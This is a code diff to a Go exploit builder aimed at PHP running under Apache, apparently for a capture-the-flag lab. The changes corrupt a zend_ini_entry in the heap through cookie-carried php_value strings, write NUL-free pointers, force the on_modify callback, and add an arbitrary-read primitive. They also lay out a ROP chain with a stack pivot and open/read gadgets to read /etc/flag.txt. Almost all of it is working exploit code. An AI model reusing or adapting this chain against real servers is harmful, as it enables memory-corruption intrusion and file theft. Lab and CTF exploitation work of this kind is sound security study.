@@ -53,8 +53,14 @@ func main() {
 	base := flag.Uint64("base", 0x7ffff3a00000, "libphp.so base (ASLR-off lab default)")
 	heap := flag.Uint64("heap", 0x555555800000, "address of value 0's chunk start in the persistent heap")
 	flag.IntVar(&stride, "stride", chunkStride, "bytes from one php_value string to the next; the lab's own entry cluster measures 0x68")
+	flag.IntVar(&valueLen, "vlen", 24, "stored length of each php_value string; raising it widens the controllable run inside one stride from 24 bytes to the whole run")
+	flag.IntVar(&fillByte, "fill", 0, "byte that fills a chain value's untouched bytes; a non-zero value stops Apache storing the string as empty when its first word is a pointer with zero high bytes")
+	flag.Int64Var(&valuePtr, "value-ptr", -1, "address to store as the corrupted entry's value string; PHP prints that string in the Content-Type charset, which turns the entry into an arbitrary read")
+	flag.IntVar(&valuePtrOff, "value-ptr-off", 0x28, "entry offset that holds the value string pointer PHP prints as the output charset")
 	flag.IntVar(&valOff, "voff", valueTextOff, "offset of a value's 24 text bytes from its chunk start")
 	flag.StringVar(&flagPath, "flag-path", "/etc/flag.txt", "file to read")
+	flag.IntVar(&ptrBytes, "ptrbytes", 8, "bytes of each pointer written into a php_value; 6 keeps the value NUL-free where the two zero high bytes would sit")
+	flag.IntVar(&entryShift, "entry-shift", 0, "move the whole chain this many bytes forward inside the corrupted entry")
 	fd := flag.Int("fd", 3, "descriptor the read() syscall uses after open()")
 	bufOff := flag.Uint64("buf", 0, "absolute read() buffer; 0 means derive it from -buf-value")
 	pathValue := flag.Int("path-value", 20, "cookie value that carries -flag-path")
@@ -97,7 +103,7 @@ func main() {
 	if buf == 0 {
 		buf = addrFor(*bufValue)
 	}
-	spec := map[string]any{"len": 24, "count": *count, "values": map[string]string{}}
+	spec := map[string]any{"len": valueLen, "count": *count, "values": map[string]string{}}
 	vals := spec["values"].(map[string]string)
 	if *str == 0 {
 		putBytes(vals, int(strAddr-entry0), []byte(flagPath))
@@ -115,8 +121,18 @@ func main() {
 		// Chunk 0: rip -> the pivot that moves rsp into the entry. The pivot also
 		// loads r8 from entry+0x40 and finishes with jmp *%r8, so that word has to
 		// be a "ret": it pops entry+0x48, which is where the chain starts.
+		//
+		// zend_restore_ini_entry_cb only calls on_modify when entry->modified is
+		// non-zero. Decompiled from the challenge's own libphp.so, the gate reads
+		// byte 0x46 of the entry, and the call is
+		// on_modify(entry, entry[0x30], entry[0x10], entry[0x18], entry[0x20], stage).
+		// The word at +0x40 is the "ret" pointer the pivot jumps through, whose top
+		// four bytes are zero, so modified has to be raised inside it explicitly.
 		putAbs(vals, 8, b+offPivotRSP)
-		putAbs(vals, 0x40, b+offRet)
+		putAbs(vals, 0x40, (b+offRet) | (uint64(modifiedByte) << 48))
+		if valuePtr >= 0 {
+			putAbs(vals, valuePtrOff, uint64(valuePtr))
+		}
 		words := []uint64{
 			b + offPopRDI, strAddr, // rdi = path
 			b + offPopRSI, 0, // rsi = flags O_RDONLY
@@ -156,7 +172,7 @@ func main() {
 			v := vals[fmt.Sprint(i)]
 			switch {
 			case v == "":
-				v = strings.Repeat("43", 24) // 'C', the labfuzz default -ckchar
+				v = strings.Repeat("43", valueLen) // 'C', the labfuzz default -ckchar
 			default:
 				if _, err := hex.DecodeString(v); err != nil {
 					v = hex.EncodeToString([]byte(v))
@@ -183,6 +199,24 @@ func main() {
 // strAddr is where the "/etc/flag.txt" string lives: one of the cookie values we
 // send, at a fixed offset from the entry once the layout is measured.
 var strAddr uint64
+
+// valueLen is the stored length of each php_value string, which is also how many bytes of
+// one stride the ini text controls. At the lab's default of 24 the remaining bytes of a
+// 0x68 stride belong to the allocator header, so a ret chain that walks 8 bytes per pop
+// loses part of every stride; a longer value makes the run contiguous.
+var valueLen = 24
+
+// fillByte fills the bytes of a chain value that no chain word touches. Zeros there make
+// Apache store a value whose text begins with a pointer's two zero high bytes as an empty
+// string, which is what forces the 500 response.
+var fillByte = 0
+
+// valuePtr, when set, becomes the corrupted entry's value string pointer. PHP prints that
+// string as the response Content-Type charset, so the entry reads any address back to us.
+var valuePtr int64 = -1
+
+// valuePtrOff is the entry offset holding that pointer in zend_ini_entry.
+var valuePtrOff = 0x28
 
 // stride and valOff describe where one php_value's 24 text bytes sit relative to the
 // previous one's. The defaults are the allocator's 56-byte small bin with a 32-byte
@@ -252,7 +286,7 @@ func addrFor(i int) uint64 {
 func place(addr uint64) (string, int, bool) {
 	if len(valTable) > 0 {
 		for i, v := range valTable {
-			if addr >= v && addr < v+24 {
+			if addr >= v && addr < v+uint64(valueLen) {
 				return fmt.Sprint(i), int(addr - v), true
 			}
 		}
@@ -260,7 +294,7 @@ func place(addr uint64) (string, int, bool) {
 	}
 	pos := int(addr) - int(entry0) + textOff - valOff
 	chunk, off := pos/stride, pos%stride
-	if off < valOff || off >= valOff+24 {
+	if off < valOff || off >= valOff+valueLen {
 		return "", 0, false
 	}
 	return fmt.Sprint(chunk), off - valOff, true
@@ -272,6 +306,15 @@ func place(addr uint64) (string, int, bool) {
 // later layout measurement says otherwise.
 var textOff = 32
 
+// entryShift moves the whole chain forward inside the entry, which is the axis to sweep
+// when the field offsets are right but the entry begins a few value chunks earlier or
+// later than the model assumes.
+var entryShift int
+
+// modifiedByte is what the chain writes to entry+0x44, the zend_ini_entry modified flag
+// that gates the on_modify call. It shares the word at +0x40 with the "ret" pointer.
+var modifiedByte = 1
+
 // flagPath is the file the chain reads, set from -flag-path.
 var flagPath string
 
@@ -280,16 +323,23 @@ var flagPath string
 // later points at. Both go through writeSpan, so the same chain works under the stride
 // model and against a -vals table: the span may split across two values only when the
 // next value's text begins exactly where the previous one's ends.
+// ptrBytes is how many bytes of a pointer the value text carries. Apache truncates a
+// php_value string at its first NUL, so the two zero high bytes of a canonical x86-64
+// pointer cost two bytes of the stored string each time. With -ptrbytes 6 the chain
+// writes only the six significant bytes and lets the next two come from the pool bytes
+// that follow the stored string, which keeps each value's text NUL-free.
+var ptrBytes = 8
+
 func putAbs(vals map[string]string, entryN int, x uint64) {
-	var s [8]byte
-	for i := 0; i < 8; i++ {
+	s := make([]byte, ptrBytes)
+	for i := 0; i < ptrBytes; i++ {
 		s[i] = byte(x >> (8 * i))
 	}
-	writeSpan(vals, entry0+uint64(entryN), s[:])
+	writeSpan(vals, entry0+uint64(entryN+entryShift), s)
 }
 
 func putBytes(vals map[string]string, entryN int, s []byte) {
-	writeSpan(vals, entry0+uint64(entryN), s)
+	writeSpan(vals, entry0+uint64(entryN+entryShift), s)
 }
 
 // writeSpan lays bytes down starting at an absolute address, taking each byte's value
@@ -301,11 +351,16 @@ func writeSpan(vals map[string]string, addr uint64, s []byte) {
 		if !ok {
 			return
 		}
-		n := 24 - off
+		n := valueLen - off
 		if n > len(s)-k {
 			n = len(s) - k
 		}
-		v := make([]byte, 24)
+		v := make([]byte, valueLen)
+		if fillByte != 0 {
+			for i := range v {
+				v[i] = byte(fillByte)
+			}
+		}
 		if cur, ok := vals[key]; ok && cur != "" {
 			// Values are written as hex, but the leak stage stores the format string as
 			// plain text, so accept either spelling.
